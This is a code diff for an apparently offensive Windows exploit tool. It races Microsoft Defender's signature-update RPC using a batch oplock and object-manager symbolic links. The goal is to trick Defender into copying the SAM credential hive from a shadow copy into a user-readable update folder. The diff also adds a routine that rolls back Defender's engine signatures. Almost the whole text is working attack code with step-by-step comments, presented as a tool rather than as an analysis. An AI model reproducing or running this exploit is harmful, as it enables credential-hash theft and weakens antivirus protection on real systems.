@@ -131,6 +131,58 @@ BOOL CreateObjMgrSymlink(const WCHAR* wszLinkPath, const WCHAR* wszTarget)
 // Trigger Defender signature update via RPC
 // ---------------------------------------------------------------------------
 
+// Thread-friendly RPC wrapper used by ExecuteRace
+typedef struct _RPC_WORKER_CTX {
+    const WCHAR* wszUpdateDir;
+    long         lResult;
+    long         lOutStatus;
+    HANDLE       hDoneEvent;
+} RPC_WORKER_CTX;
+
+static DWORD WINAPI RpcWorkerThread(LPVOID lpParam)
+{
+    RPC_WORKER_CTX* p = (RPC_WORKER_CTX*)lpParam;
+    TriggerDefenderUpdate(p->wszUpdateDir);
+    if (p->hDoneEvent) SetEvent(p->hDoneEvent);
+    return 0;
+}
+
+BOOL RollbackDefenderEngine(void)
+{
+    RPC_STATUS rpcStatus;
+    RPC_WSTR pszBinding = NULL;
+
+    rpcStatus = RpcStringBindingComposeW(
+        NULL,
+        (RPC_WSTR)L"ncalrpc",
+        NULL,
+        (RPC_WSTR)L"IMpService77BDAF73-B396-481F-9042-AD358843EC24",
+        NULL,
+        &pszBinding);
+    if (rpcStatus != RPC_S_OK) {
+        LOG_ERR("Rollback: RpcStringBindingComposeW failed: %u", rpcStatus);
+        return FALSE;
+    }
+
+    rpcStatus = RpcBindingFromStringBindingW(pszBinding, &windefend_IfHandle);
+    RpcStringFreeW(&pszBinding);
+    if (rpcStatus != RPC_S_OK) {
+        LOG_ERR("Rollback: RpcBindingFromStringBindingW failed: %u", rpcStatus);
+        return FALSE;
+    }
+
+    long lOutStatus = 0;
+    long lResult = Proc43_ServerMpRollbackEngineSignature(
+        windefend_IfHandle,
+        0,    // arg_1: signature type AntiVirus
+        0,    // arg_2: rollback target 0 (nearest valid prior)
+        &lOutStatus);
+    LOG_OK("Proc43 (rollback) returned: 0x%08lX (out_status: 0x%08lX)", lResult, lOutStatus);
+
+    RpcBindingFree(&windefend_IfHandle);
+    return (lResult == 0);
+}
+
 BOOL TriggerDefenderUpdate(const WCHAR* wszUpdateDir)
 {
     RPC_STATUS rpcStatus;
@@ -184,103 +236,120 @@ BOOL TriggerDefenderUpdate(const WCHAR* wszUpdateDir)
 typedef struct _OPLOCK_RACE_CTX {
     HANDLE              hOplockFile;
     OVERLAPPED          Ovl;
-    const WCHAR*        wszUpdateDir;
+    const WCHAR*        wszUpdateDir;     // filesystem dir (still used for cleanup)
     const WCHAR*        wszVSSDevice;
     const WCHAR*        wszTargetFile;
     WCHAR*              wszOutFile;
     BOOL                bSuccess;
     HANDLE              hOplockBroken;
+
+    // Obj-mgr indirection (upstream BlueHammer commit bed154d technique)
+    HANDLE              hObjWorkDir;      // \Sessions\<sid>\BaseNamedObjects\<UUID>
+    HANDLE              hWdSymlink;       // <objworkdir>\WDUpdateDirectory
+    HANDLE              hLeakSymlink;     // <objworkdir>\mpengine.dll  (created on break)
+    WCHAR               wszObjDirPath[MAX_PATH];   // \Sessions\<sid>\BaseNamedObjects\<UUID>
 } OPLOCK_RACE_CTX;
 
-// Thread that waits for oplock break and does the junction swap
+// Thread that waits for oplock break and does the obj-mgr swap.
+//
+// Pre-state (set up in ExecuteRace before dispatching Proc42):
+//   hObjWorkDir = \Sessions\<sid>\BaseNamedObjects\<UUID>      (obj-mgr dir)
+//   hWdSymlink  = <objworkdir>\WDUpdateDirectory               (obj-mgr link)
+//                 → \??\<filesystem update dir>
+//   Defender called via path:
+//     \\?\GLOBALROOT\Sessions\<sid>\BaseNamedObjects\<UUID>\WDUpdateDirectory\mpengine.dll
+//
+// Post-swap state (after this thread runs):
+//   WDUpdateDirectory  → <objworkdir>           (self-loop)
+//   <objworkdir>\mpengine.dll  → \??\GLOBALROOT\Device\HarddiskVolumeShadowCopy<N>\Windows\System32\config\SAM
+// So Defender's resumed open walks pure obj-mgr → device → SAM.
 static DWORD WINAPI OplockBreakThread(LPVOID lpParam)
 {
     OPLOCK_RACE_CTX* pCtx = (OPLOCK_RACE_CTX*)lpParam;
 
-    LOG_INFO("Waiting for oplock break on mpasbase.vdm...");
+    LOG_INFO("Waiting for oplock break on mpengine.dll...");
 
-    // Wait for the oplock to break (Defender tries to open the file)
     DWORD cbReturned;
-    BOOL bResult = GetOverlappedResult(pCtx->hOplockFile, &pCtx->Ovl, &cbReturned, TRUE);
+    GetOverlappedResult(pCtx->hOplockFile, &pCtx->Ovl, &cbReturned, TRUE);
 
-    LOG_OK("Oplock broken — Defender opened mpasbase.vdm");
+    LOG_OK("Oplock broken — Defender opened mpengine.dll");
     SetEvent(pCtx->hOplockBroken);
 
-    // Step 1: Rename mpasbase.vdm OUT of the update directory using our
-    // own DELETE-access handle (matches upstream FunnyApp.cpp:3193). This
-    // works even though Defender holds a separate read handle, because
-    // SetFileInformationByHandle uses our handle's DELETE right.
-    WCHAR wszNewVdmName[MAX_PATH];
-    wsprintfW(wszNewVdmName, L"%s.WDFOO", pCtx->wszUpdateDir);
-
-    SIZE_T cbName = (wcslen(wszNewVdmName) + 1) * sizeof(WCHAR);
-    SIZE_T cbInfo = sizeof(FILE_RENAME_INFO) + cbName;
-    FILE_RENAME_INFO* pRen = (FILE_RENAME_INFO*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, cbInfo);
-    pRen->ReplaceIfExists = TRUE;
-    pRen->RootDirectory   = NULL;
-    pRen->FileNameLength  = (DWORD)((wcslen(wszNewVdmName)) * sizeof(WCHAR));
-    memcpy(pRen->FileName, wszNewVdmName, cbName);
-
-    if (!SetFileInformationByHandle(pCtx->hOplockFile, FileRenameInfo, pRen, (DWORD)cbInfo)) {
-        LOG_ERR("SetFileInformationByHandle(rename mpasbase.vdm) failed: %u", GetLastError());
-        HeapFree(GetProcessHeap(), 0, pRen);
-        CloseHandle(pCtx->hOplockFile);
-        pCtx->hOplockFile = NULL;
-        pCtx->bSuccess = FALSE;
-        return 1;
-    }
-    HeapFree(GetProcessHeap(), 0, pRen);
-    LOG_OK("Renamed mpasbase.vdm out -> %S", wszNewVdmName);
-
-    // Do NOT close hOplockFile yet — closing releases the oplock and lets
-    // Defender resume its open. We need the entire junction+symlink chain
-    // to be in place first, otherwise Defender's reopen fails with
-    // FILE_NOT_FOUND. Match upstream FunnyApp.cpp:3287 which closes only
-    // after the obj-mgr symlink is created.
-
-    // Step 2: Move the update directory aside
-    WCHAR wszOrigRenamed[MAX_PATH];
-    wsprintfW(wszOrigRenamed, L"%s_orig", pCtx->wszUpdateDir);
-
-    if (!MoveFileW(pCtx->wszUpdateDir, wszOrigRenamed)) {
-        LOG_ERR("Failed to rename update dir: %u", GetLastError());
-        pCtx->bSuccess = FALSE;
-        return 1;
-    }
-    LOG_OK("Renamed update dir -> %S", wszOrigRenamed);
-
-    // Step 3: Create junction at the original path pointing to \BaseNamedObjects\Restricted
-    // First create empty dir at the original path
-    if (!CreateJunctionPoint(pCtx->wszUpdateDir, L"\\BaseNamedObjects\\Restricted")) {
-        LOG_ERR("Failed to create junction");
-        // Try to restore
-        MoveFileW(wszOrigRenamed, pCtx->wszUpdateDir);
-        pCtx->bSuccess = FALSE;
-        return 1;
+    // Step 1: Drop the original WDUpdateDirectory symlink (which points to
+    //         the filesystem update dir). Object-manager symlink names are
+    //         removed when the handle is closed.
+    if (pCtx->hWdSymlink) {
+        g_Nt.NtClose(pCtx->hWdSymlink);
+        pCtx->hWdSymlink = NULL;
     }
 
-    // Step 4: Create object manager symlink
-    // \BaseNamedObjects\Restricted\mpasbase.vdm → \Device\HarddiskVolumeShadowCopyN\Windows\System32\config\SAM
-    WCHAR wszSymlinkPath[MAX_PATH];
-    wsprintfW(wszSymlinkPath, L"\\BaseNamedObjects\\Restricted\\mpasbase.vdm");
+    // Step 2: Re-create WDUpdateDirectory as a SELF-LOOP pointing at
+    //         hObjWorkDir. After resolution, Defender's path becomes
+    //         \Sessions\<sid>\BaseNamedObjects\<UUID>\mpengine.dll
+    //         which lives entirely in obj-mgr namespace.
+    {
+        UNICODE_STRING usName;
+        OBJECT_ATTRIBUTES oa;
+        g_Nt.RtlInitUnicodeString(&usName, L"WDUpdateDirectory");
+        memset(&oa, 0, sizeof(oa));
+        oa.Length     = sizeof(oa);
+        oa.ObjectName = &usName;
+        oa.RootDirectory = pCtx->hObjWorkDir;
+        oa.Attributes = OBJ_CASE_INSENSITIVE;
 
-    WCHAR wszVSSTarget[MAX_PATH];
-    wsprintfW(wszVSSTarget, L"%s%s", pCtx->wszVSSDevice, pCtx->wszTargetFile);
+        UNICODE_STRING usTarget;
+        g_Nt.RtlInitUnicodeString(&usTarget, pCtx->wszObjDirPath);
 
-    if (!CreateObjMgrSymlink(wszSymlinkPath, wszVSSTarget)) {
-        LOG_ERR("Failed to create ObjMgr symlink");
-        if (pCtx->hOplockFile) { CloseHandle(pCtx->hOplockFile); pCtx->hOplockFile = NULL; }
-        pCtx->bSuccess = FALSE;
-        return 1;
+        NTSTATUS st = g_Nt.NtCreateSymbolicLinkObject(
+            &pCtx->hWdSymlink, SYMBOLIC_LINK_ALL_ACCESS, &oa, &usTarget);
+        if (!NT_SUCCESS(st)) {
+            LOG_ERR("Recreate WDUpdateDirectory self-loop failed: 0x%08X", st);
+            CloseHandle(pCtx->hOplockFile);
+            pCtx->hOplockFile = NULL;
+            pCtx->bSuccess = FALSE;
+            return 1;
+        }
+    }
+    LOG_OK("Re-pointed WDUpdateDirectory -> %S (self-loop)", pCtx->wszObjDirPath);
+
+    // Step 3: Create mpengine.dll symlink in <objworkdir> targeting
+    //         \??\GLOBALROOT\Device\HarddiskVolumeShadowCopy<N>\<targetfile>
+    {
+        UNICODE_STRING usName;
+        OBJECT_ATTRIBUTES oa;
+        g_Nt.RtlInitUnicodeString(&usName, L"mpengine.dll");
+        memset(&oa, 0, sizeof(oa));
+        oa.Length     = sizeof(oa);
+        oa.ObjectName = &usName;
+        oa.RootDirectory = pCtx->hObjWorkDir;
+        oa.Attributes = OBJ_CASE_INSENSITIVE;
+
+        WCHAR wszTarget[MAX_PATH];
+        wsprintfW(wszTarget, L"\\??\\GLOBALROOT%s%s",
+                  pCtx->wszVSSDevice, pCtx->wszTargetFile);
+
+        UNICODE_STRING usTarget;
+        g_Nt.RtlInitUnicodeString(&usTarget, wszTarget);
+
+        NTSTATUS st = g_Nt.NtCreateSymbolicLinkObject(
+            &pCtx->hLeakSymlink, SYMBOLIC_LINK_ALL_ACCESS, &oa, &usTarget);
+        if (!NT_SUCCESS(st)) {
+            LOG_ERR("Create mpengine.dll leak symlink failed: 0x%08X", st);
+            CloseHandle(pCtx->hOplockFile);
+            pCtx->hOplockFile = NULL;
+            pCtx->bSuccess = FALSE;
+            return 1;
+        }
+        LOG_OK("Leak symlink: <objworkdir>\\mpengine.dll -> %S", wszTarget);
     }
 
-    // NOW release the oplock — Defender's open resumes and walks
-    // junction → \BaseNamedObjects\Restricted → mpasbase.vdm symlink → SAM
+    // Step 4: Release the oplock — Defender's open resumes and walks the
+    //         pure obj-mgr chain to the snapshot SAM.
     CloseHandle(pCtx->hOplockFile);
     pCtx->hOplockFile = NULL;
 
     pCtx->bSuccess = TRUE;
-    LOG_OK("Race primitives in place — Defender will follow junction chain");
+    LOG_OK("Race primitives in place — Defender will follow obj-mgr chain");
     return 0;
 }
 
@@ -297,12 +366,110 @@ BOOL ExecuteRace(
 {
     LOG_INFO("=== TOCTOU Race: Stage Begin ===");
 
-    // Step 1: Place batch oplock on mpasbase.vdm in the update directory
-    WCHAR wszVdmPath[MAX_PATH];
-    wsprintfW(wszVdmPath, L"%s\\mpasbase.vdm", wszUpdateDir);
+    // ---- Step 1: Snapshot existing Definition Updates subdirs ----
+    // After the race we'll diff against this set to find the new dir
+    // Defender created for OUR run.
+    WCHAR wszExistingDirs[64][MAX_PATH];
+    DWORD nExistingDirs = 0;
+    {
+        WCHAR wszSearch[MAX_PATH];
+        wsprintfW(wszSearch, L"%s\\*", WD_UPDATE_BASE);
+        WIN32_FIND_DATAW fd;
+        HANDLE hFind = FindFirstFileW(wszSearch, &fd);
+        if (hFind != INVALID_HANDLE_VALUE) {
+            do {
+                if ((fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) &&
+                    fd.cFileName[0] != L'.' && nExistingDirs < 64) {
+                    wcscpy_s(wszExistingDirs[nExistingDirs++], MAX_PATH, fd.cFileName);
+                }
+            } while (FindNextFileW(hFind, &fd));
+            FindClose(hFind);
+        }
+    }
+    LOG_INFO("Snapshot of existing Definition Updates subdirs: %u", nExistingDirs);
 
-    // DELETE access is required so we can rename via SetFileInformationByHandle
-    // after the oplock breaks (matching upstream's approach in TriggerWDForVS).
+    // ---- Step 2: Build the obj-mgr indirection ----
+    // (a) Create \Sessions\<sid>\BaseNamedObjects\<UUID> obj-mgr dir
+    // (b) Create <objworkdir>\WDUpdateDirectory symlink → \??\<filesystem dir>
+    // (c) Hand Proc42 the GLOBALROOT path through that symlink
+    OPLOCK_RACE_CTX raceCtx = { 0 };
+    raceCtx.wszUpdateDir  = wszUpdateDir;
+    raceCtx.wszVSSDevice  = wszVSSDevice;
+    raceCtx.wszTargetFile = wszTargetFile;
+    raceCtx.wszOutFile    = wszOutFile;
+
+    DWORD dwSessionId = 0;
+    ProcessIdToSessionId(GetCurrentProcessId(), &dwSessionId);
+
+    // Generate per-run UUID for the obj-mgr dir name
+    GUID guid;
+    if (CoCreateGuid(&guid) != S_OK) {
+        LOG_ERR("CoCreateGuid failed");
+        return FALSE;
+    }
+    WCHAR wszGuid[64];
+    StringFromGUID2(guid, wszGuid, 64);
+
+    wsprintfW(raceCtx.wszObjDirPath, L"\\Sessions\\%u\\BaseNamedObjects\\%s",
+              dwSessionId, wszGuid);
+
+    // Create the obj-mgr directory
+    {
+        UNICODE_STRING usName;
+        OBJECT_ATTRIBUTES oa;
+        g_Nt.RtlInitUnicodeString(&usName, raceCtx.wszObjDirPath);
+        memset(&oa, 0, sizeof(oa));
+        oa.Length = sizeof(oa);
+        oa.ObjectName = &usName;
+        oa.Attributes = OBJ_CASE_INSENSITIVE;
+
+        NTSTATUS st = g_Nt.NtCreateDirectoryObjectEx(
+            &raceCtx.hObjWorkDir, GENERIC_ALL, &oa, NULL, 0);
+        if (!NT_SUCCESS(st)) {
+            LOG_ERR("NtCreateDirectoryObjectEx(%S) failed: 0x%08X",
+                    raceCtx.wszObjDirPath, st);
+            return FALSE;
+        }
+    }
+    LOG_OK("Created obj-mgr dir: %S", raceCtx.wszObjDirPath);
+
+    // Create WDUpdateDirectory symlink → \??\<filesystem update dir>
+    {
+        UNICODE_STRING usName;
+        OBJECT_ATTRIBUTES oa;
+        g_Nt.RtlInitUnicodeString(&usName, L"WDUpdateDirectory");
+        memset(&oa, 0, sizeof(oa));
+        oa.Length = sizeof(oa);
+        oa.ObjectName = &usName;
+        oa.RootDirectory = raceCtx.hObjWorkDir;
+        oa.Attributes = OBJ_CASE_INSENSITIVE;
+
+        WCHAR wszFsTarget[MAX_PATH];
+        wsprintfW(wszFsTarget, L"\\??\\%s", wszUpdateDir);
+
+        UNICODE_STRING usTarget;
+        g_Nt.RtlInitUnicodeString(&usTarget, wszFsTarget);
+
+        NTSTATUS st = g_Nt.NtCreateSymbolicLinkObject(
+            &raceCtx.hWdSymlink, SYMBOLIC_LINK_ALL_ACCESS, &oa, &usTarget);
+        if (!NT_SUCCESS(st)) {
+            LOG_ERR("Create WDUpdateDirectory symlink failed: 0x%08X", st);
+            g_Nt.NtClose(raceCtx.hObjWorkDir); raceCtx.hObjWorkDir = NULL;
+            return FALSE;
+        }
+        LOG_OK("Created WDUpdateDirectory symlink -> %S", wszFsTarget);
+    }
+
+    // The path Defender will receive
+    WCHAR wszGlobalRootDir[MAX_PATH];
+    wsprintfW(wszGlobalRootDir, L"\\\\?\\GLOBALROOT\\Sessions\\%u\\BaseNamedObjects\\%s\\WDUpdateDirectory",
+              dwSessionId, wszGuid);
+    LOG_INFO("Defender will see: %S", wszGlobalRootDir);
+
+    // ---- Step 3: Open mpengine.dll via the GLOBALROOT path, set batch oplock ----
+    WCHAR wszVdmPath[MAX_PATH];
+    wsprintfW(wszVdmPath, L"%s\\mpengine.dll", wszGlobalRootDir);
+
     HANDLE hVdm = CreateFileW(
         wszVdmPath,
         GENERIC_READ | DELETE | SYNCHRONIZE,
@@ -312,106 +479,111 @@ BOOL ExecuteRace(
         FILE_FLAG_OVERLAPPED,
         NULL
     );
-
     if (hVdm == INVALID_HANDLE_VALUE) {
-        LOG_ERR("Failed to open mpasbase.vdm for oplock: %u", GetLastError());
+        LOG_ERR("Failed to open mpengine.dll via GLOBALROOT for oplock: %u", GetLastError());
+        if (raceCtx.hWdSymlink)  { g_Nt.NtClose(raceCtx.hWdSymlink);  raceCtx.hWdSymlink  = NULL; }
+        if (raceCtx.hObjWorkDir) { g_Nt.NtClose(raceCtx.hObjWorkDir); raceCtx.hObjWorkDir = NULL; }
         return FALSE;
     }
 
-    OPLOCK_RACE_CTX raceCtx = { 0 };
-    raceCtx.hOplockFile = hVdm;
-    raceCtx.wszUpdateDir = wszUpdateDir;
-    raceCtx.wszVSSDevice = wszVSSDevice;
-    raceCtx.wszTargetFile = wszTargetFile;
-    raceCtx.wszOutFile = wszOutFile;
+    raceCtx.hOplockFile   = hVdm;
     raceCtx.hOplockBroken = CreateEventW(NULL, TRUE, FALSE, NULL);
+    raceCtx.Ovl.hEvent    = CreateEventW(NULL, TRUE, FALSE, NULL);
 
-    memset(&raceCtx.Ovl, 0, sizeof(OVERLAPPED));
-    raceCtx.Ovl.hEvent = CreateEventW(NULL, TRUE, FALSE, NULL);
-
-    // Request batch oplock
     DWORD cbReturned;
-    BOOL bOplock = DeviceIoControl(
-        hVdm,
-        FSCTL_REQUEST_BATCH_OPLOCK,
-        NULL, 0,
-        NULL, 0,
-        &cbReturned,
-        &raceCtx.Ovl
-    );
-
-    if (!bOplock && GetLastError() != ERROR_IO_PENDING) {
+    DeviceIoControl(hVdm, FSCTL_REQUEST_BATCH_OPLOCK, NULL, 0, NULL, 0, &cbReturned, &raceCtx.Ovl);
+    if (GetLastError() != ERROR_IO_PENDING) {
         LOG_ERR("Failed to request batch oplock: %u", GetLastError());
-        CloseHandle(hVdm);
+        CloseHandle(hVdm); CloseHandle(raceCtx.hOplockBroken); CloseHandle(raceCtx.Ovl.hEvent);
+        if (raceCtx.hWdSymlink)  { g_Nt.NtClose(raceCtx.hWdSymlink);  raceCtx.hWdSymlink  = NULL; }
+        if (raceCtx.hObjWorkDir) { g_Nt.NtClose(raceCtx.hObjWorkDir); raceCtx.hObjWorkDir = NULL; }
         return FALSE;
     }
-    LOG_OK("Batch oplock set on mpasbase.vdm");
+    LOG_OK("Batch oplock set on mpengine.dll (via GLOBALROOT)");
 
-    // Step 2: Start oplock break handler thread
-    HANDLE hThread = CreateThread(NULL, 0, OplockBreakThread, &raceCtx, 0, NULL);
-    if (!hThread) {
-        LOG_ERR("Failed to create oplock break thread");
-        CloseHandle(hVdm);
-        return FALSE;
-    }
-
-    // Step 3: Trigger Defender to process the update (this will cause it to open mpasbase.vdm)
-    LOG_INFO("Triggering Defender signature update RPC...");
-    TriggerDefenderUpdate(wszUpdateDir);
-
-    // Step 4: Wait for the race to complete
-    DWORD dwWait = WaitForSingleObject(hThread, 30000);
-    if (dwWait != WAIT_OBJECT_0) {
-        LOG_ERR("Race thread timed out");
-        TerminateThread(hThread, 1);
-        CloseHandle(hThread);
+    // ---- Step 4: Start oplock break handler thread ----
+    HANDLE hOplockThread = CreateThread(NULL, 0, OplockBreakThread, &raceCtx, 0, NULL);
+    if (!hOplockThread) {
+        LOG_ERR("CreateThread(OplockBreak) failed");
+        CloseHandle(hVdm); CloseHandle(raceCtx.hOplockBroken); CloseHandle(raceCtx.Ovl.hEvent);
+        if (raceCtx.hWdSymlink)  { g_Nt.NtClose(raceCtx.hWdSymlink);  raceCtx.hWdSymlink  = NULL; }
+        if (raceCtx.hObjWorkDir) { g_Nt.NtClose(raceCtx.hObjWorkDir); raceCtx.hObjWorkDir = NULL; }
         return FALSE;
     }
 
-    CloseHandle(hThread);
+    // ---- Step 5: Dispatch RPC worker — Proc42 receives the GLOBALROOT path ----
+    RPC_WORKER_CTX rpcCtx = { 0 };
+    rpcCtx.wszUpdateDir = wszGlobalRootDir;   // <-- the obj-mgr indirected path
+    rpcCtx.hDoneEvent   = CreateEventW(NULL, TRUE, FALSE, NULL);
+    HANDLE hRpcThread = CreateThread(NULL, 0, RpcWorkerThread, &rpcCtx, 0, NULL);
+    if (!hRpcThread) {
+        LOG_ERR("CreateThread(RpcWorker) failed: %u", GetLastError());
+        TerminateThread(hOplockThread, 1);
+        CloseHandle(hOplockThread); CloseHandle(hVdm);
+        CloseHandle(raceCtx.hOplockBroken); CloseHandle(raceCtx.Ovl.hEvent);
+        CloseHandle(rpcCtx.hDoneEvent);
+        return FALSE;
+    }
+    LOG_INFO("Proc42 dispatched in worker thread");
+
+    // ---- Step 5: Wait for both threads to settle ----
+    HANDLE both[2] = { hOplockThread, hRpcThread };
+    WaitForMultipleObjects(2, both, TRUE, 60000);
+
+    CloseHandle(hOplockThread);
+    CloseHandle(hRpcThread);
     CloseHandle(raceCtx.hOplockBroken);
     if (raceCtx.Ovl.hEvent) CloseHandle(raceCtx.Ovl.hEvent);
+    CloseHandle(rpcCtx.hDoneEvent);
+
+    // Tear down obj-mgr indirection (handles unname themselves on close)
+    if (raceCtx.hLeakSymlink) { g_Nt.NtClose(raceCtx.hLeakSymlink); raceCtx.hLeakSymlink = NULL; }
+    if (raceCtx.hWdSymlink)   { g_Nt.NtClose(raceCtx.hWdSymlink);   raceCtx.hWdSymlink   = NULL; }
+    if (raceCtx.hObjWorkDir)  { g_Nt.NtClose(raceCtx.hObjWorkDir);  raceCtx.hObjWorkDir  = NULL; }
 
     if (!raceCtx.bSuccess) {
         LOG_ERR("Race failed");
         return FALSE;
     }
 
-    // Step 5: Find the output file — Defender should have copied the SAM file
-    // into its definition update directory as a user-readable copy
-    // Look in the Defender update base for recently modified files
-    WCHAR wszSearch[MAX_PATH];
-    wsprintfW(wszSearch, L"%s\\*", WD_UPDATE_BASE);
-
-    WIN32_FIND_DATAW fd;
-    HANDLE hFind = FindFirstFileW(wszSearch, &fd);
-    if (hFind != INVALID_HANDLE_VALUE) {
-        FILETIME ftNewest = { 0 };
-        WCHAR wszNewestDir[MAX_PATH] = { 0 };
-
-        do {
-            if ((fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) &&
-                fd.cFileName[0] != L'.')
-            {
-                if (CompareFileTime(&fd.ftLastWriteTime, &ftNewest) > 0) {
-                    ftNewest = fd.ftLastWriteTime;
-                    wsprintfW(wszNewestDir, L"%s\\%s", WD_UPDATE_BASE, fd.cFileName);
+    // ---- Step 6: Diff Definition Updates dirs to find the new one ----
+    WCHAR wszNewDef[MAX_PATH] = { 0 };
+    {
+        WCHAR wszSearch[MAX_PATH];
+        wsprintfW(wszSearch, L"%s\\*", WD_UPDATE_BASE);
+        WIN32_FIND_DATAW fd;
+        HANDLE hFind = FindFirstFileW(wszSearch, &fd);
+        if (hFind != INVALID_HANDLE_VALUE) {
+            do {
+                if ((fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) &&
+                    fd.cFileName[0] != L'.') {
+                    BOOL bWasExisting = FALSE;
+                    for (DWORD i = 0; i < nExistingDirs; i++) {
+                        if (_wcsicmp(wszExistingDirs[i], fd.cFileName) == 0) {
+                            bWasExisting = TRUE; break;
+                        }
+                    }
+                    if (!bWasExisting) {
+                        wsprintfW(wszNewDef, L"%s\\%s", WD_UPDATE_BASE, fd.cFileName);
+                        break;
+                    }
                 }
-            }
-        } while (FindNextFileW(hFind, &fd));
-        FindClose(hFind);
-
-        if (wszNewestDir[0]) {
-            // Look for mpasbase.vdm in this directory — it should actually be the SAM file
-            wsprintfW(wszOutFile, L"%s\\mpasbase.vdm", wszNewestDir);
-            if (GetFileAttributesW(wszOutFile) != INVALID_FILE_ATTRIBUTES) {
-                LOG_OK("Leaked file found: %S", wszOutFile);
-                return TRUE;
-            }
+            } while (FindNextFileW(hFind, &fd));
+            FindClose(hFind);
         }
     }
 
-    LOG_WARN("Could not locate leaked file in Defender update dirs");
-    wsprintfW(wszOutFile, L"%s\\mpasbase.vdm", wszUpdateDir);
+    if (!wszNewDef[0]) {
+        LOG_ERR("No new Definition Updates subdir found after race");
+        return FALSE;
+    }
+    LOG_OK("Defender's new subdir: %S", wszNewDef);
+
+    wsprintfW(wszOutFile, L"%s\\mpengine.dll", wszNewDef);
+    if (GetFileAttributesW(wszOutFile) == INVALID_FILE_ATTRIBUTES) {
+        LOG_ERR("New subdir has no mpengine.dll: %S", wszOutFile);
+        return FALSE;
+    }
+    LOG_OK("Leaked file: %S", wszOutFile);
     return TRUE;
 }
